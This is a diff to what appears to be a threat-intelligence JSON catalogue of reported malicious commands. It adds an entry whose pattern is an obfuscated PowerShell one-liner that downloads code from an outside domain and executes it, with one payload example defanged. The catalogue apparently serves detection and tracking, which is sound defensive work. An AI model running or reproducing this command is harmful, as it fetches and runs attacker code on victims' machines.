@@ -942,6 +942,19 @@
     ]
   },
   {
+    "Pattern": "powershell \"function env { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = env(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf.com/CQi1` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); env $d.Content\"",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-17T17:40:06.823000+00:00",
+    "LastSeen": "2026-12-17T17:40:06.823000+00:00",
+    "ReportIds": [
+      "cmxruh8sv05790omlq5y6p7uf"
+    ],
+    "PayloadExamples": [
+      "powershell \"function env { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = env(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf[.]com/CQi1` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); env $d.Content\""
+    ]
+  },
+  {
     "Pattern": "powershell \"function lhe { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = lhe(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf.com/BOUG` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); lhe $d.Content\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
